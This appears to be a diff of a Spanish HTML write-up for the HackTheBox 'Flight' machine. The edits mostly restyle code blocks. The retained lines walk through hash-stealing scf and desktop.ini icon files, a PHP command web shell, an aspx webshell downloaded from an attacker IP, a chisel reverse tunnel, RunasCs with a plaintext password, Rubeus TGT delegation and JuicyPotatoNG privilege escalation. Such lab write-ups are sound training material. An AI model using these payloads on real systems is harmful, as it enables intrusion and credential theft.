@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -406,7 +405,7 @@ drw-rw-rw-          0  Thu May  4 08:22:01 2023 js</span>
 <br><h3 class="post-title">Access - c.bum</h3><br>
 
 <p class="plain-text">Un posible ataque como en <a href="/hackthebox/driver/">Driver</a> es cargar un archivo <code class="language-plaintext highlighter-rouge">scf</code> para cuando un usuario intente ver el <code class="language-plaintext highlighter-rouge">icono</code> este se carge de un recurso <code class="language-plaintext highlighter-rouge">smb</code> externo que crearemos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[</span><span class="na">Shell</span><span class="p">]
 </span><span class="o">IconFile</span><span class="p">=</span><span class="s">\\10.10.14.10\kali\pwned.ico  </span>
 </code></pre></div></div><br>
@@ -424,7 +423,7 @@ Type help for list of commands
 </code></pre></div></div><br>
 
 <p class="plain-text">Viendo algunas <a href="https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/">alternativas</a> para conseguir el <code class="language-plaintext highlighter-rouge">hash</code> de un usuario mediante el <code class="language-plaintext highlighter-rouge">icono</code> podemos ver la de los archivos <code class="language-plaintext highlighter-rouge">desktop.ini</code> donde la <code class="language-plaintext highlighter-rouge">sintaxis</code> es muy parecida</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[</span><span class="na">.ShellClassInfo</span><span class="p">]
 </span><span class="o">IconResource</span><span class="p">=</span><span class="s">\\10.10.14.10\kali\pwned.ico  </span>
 </code></pre></div></div><br>
@@ -488,7 +487,7 @@ Session completed.</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sabemos que <code class="language-plaintext highlighter-rouge">flight.htb</code> corre php asi que creamos un <code class="language-plaintext highlighter-rouge">php</code> que nos ejecute un <code class="language-plaintext highlighter-rouge">comando</code> a nivel de sistema controlado por una petición con el parametro <code class="language-plaintext highlighter-rouge">cmd</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?php
     </span><span class="no">system</span><span class="p">($_REQUEST[</span><span class="s">'cmd'</span><span class="p">]);  
 ?></span>
@@ -551,7 +550,7 @@ PS C:\xampp\htdocs\flight.htb></span>
 <br><h3 class="post-title">Shell - c.bum</h3><br>
 
 <p class="plain-text">Con <code class="language-plaintext highlighter-rouge">netstat</code> listamos los <code class="language-plaintext highlighter-rouge">puertos</code> internos y encontramos uno al que de antes no teniamos acceso, hay un servicio en el puerto <code class="language-plaintext highlighter-rouge">8000</code> que corre solo <code class="language-plaintext highlighter-rouge">internamente</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\xampp\htdocs\flight.htb> </span><span class="am">netstat </span><span class="c1">-oat</span><span class="p">
 
 Active Connections
@@ -591,7 +590,7 @@ PS C:\xampp\htdocs\flight.htb></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos usar <code class="language-plaintext highlighter-rouge">chisel</code> hacia nuestro host para pasar el puerto <code class="language-plaintext highlighter-rouge">8000</code> interno de la máquina a nuesto <code class="language-plaintext highlighter-rouge">8000</code> de nuestro <code class="language-plaintext highlighter-rouge">host</code> para asi tener <code class="language-plaintext highlighter-rouge">acceso</code> de manera sencilla</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:8000:127.0.0.1:8000  
 PS C:\ProgramData></span>
 </code></pre></div></div><br>
@@ -607,7 +606,7 @@ server: session#1: tun: proxy#R:8000=>8000: Listening</span>
 <a href="/hackthebox/flight/6.png" target="_blank"><div><p><img src="/hackthebox/flight/6.png"></p></div></a>
 
 <p class="plain-text">Con <code class="language-plaintext highlighter-rouge">icacls</code> listamos los <code class="language-plaintext highlighter-rouge">permisos</code> de la ruta donde esta montado el servidor, podemos ver que el usuario <code class="language-plaintext highlighter-rouge">C.Bum</code> tiene acceso de <code class="language-plaintext highlighter-rouge">escritura</code> en ese directorio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">icacls </span><span class="p">C:\inetpub\development
 C:\inetpub\development flight\C.Bum:(OI)(CI)(W)
                        NT SERVICE\TrustedInstaller:(I)(F)
@@ -625,7 +624,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">De antes tenemos las <code class="language-plaintext highlighter-rouge">credenciales</code> de C.Bum, haciendo uso de <a href="https://github.com/antonioCoco/RunasCs">RunasCs</a> que es muy parecido a <code class="language-plaintext highlighter-rouge">Runas</code> pero nos permite declarar la <code class="language-plaintext highlighter-rouge">contraseña</code> desde el propio <code class="language-plaintext highlighter-rouge">comando</code> podemos ejecutar un comando como el, ejecutaremos el <code class="language-plaintext highlighter-rouge">shell.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Import-Module</span><span class="p"> .\Invoke-RunasCs.ps1
 PS C:\ProgramData> </span><span class="am">Invoke-RunasCs </span><span class="p">C.Bum Tikkycoll_431012284 C:\ProgramData\shell.exe  
 
@@ -665,7 +664,7 @@ X-Powered-By: ASP.NET</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos simplemente subir una <a href="https://github.com/tennc/webshell/blob/master/fuzzdb-webshell/asp/cmd.aspx">webshell</a> en aspx al directorio <code class="language-plaintext highlighter-rouge">development</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\development> </span><span class="am">curl </span><span class="p">10.10.14.10/cmd.aspx </span><span class="c1">-o </span><span class="p">cmd.aspx  
 PS C:\inetpub\development></span>
 </code></pre></div></div><br>
@@ -694,7 +693,7 @@ PS C:\inetpub\development></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Para explotar esto, podriamos usar <code class="language-plaintext highlighter-rouge">net</code> y crear un servidor <code class="language-plaintext highlighter-rouge">smb</code> de nuestro para tramitar una <code class="language-plaintext highlighter-rouge">autenticación</code> a el y asi recibir el hash <code class="language-plaintext highlighter-rouge">NTLMv2</code> de la máquina</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\development> </span><span class="am">net </span><span class="p">use \\10.10.14.10\kali  
 PS C:\inetpub\development></span>
 </code></pre></div></div><br>
@@ -718,7 +717,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Usaremos <a href="https://github.com/GhostPack/Rubeus">Rubeus.exe</a> para solicitar un <code class="language-plaintext highlighter-rouge">TGT</code> para la cuenta de la máquina <code class="language-plaintext highlighter-rouge">G0$</code></P>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\Rubeus.exe </span><span class="p">tgtdeleg /nowrap
 
    ______        _                      
@@ -812,7 +811,7 @@ PS C:\Users\Administrator\Documents></span>
 <br><h3 class="post-title">Extra - Administrator</h3><br>
 
 <p class="plain-text">Hay otra <code class="language-plaintext highlighter-rouge">via</code> para escalar privilegios probablemente no intencionada que es mediante el privilegio <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> que tiene <code class="language-plaintext highlighter-rouge">defaultapppool</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\development> </span><span class="am">whoami </span><span class="p">/priv
 
 PRIVILEGES INFORMATION
@@ -833,7 +832,7 @@ PS C:\inetpub\development></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos simplemente usar <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> para ejecutar el <code class="language-plaintext highlighter-rouge">shell.exe</code>, al hacerlo recibimos la shell como <code class="language-plaintext highlighter-rouge">nt authority\system</code> que tiene maximos privilegios</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t </span><span class="p">* </span><span class="c1">-p </span><span class="p">shell.exe
 
          JuicyPotatoNG
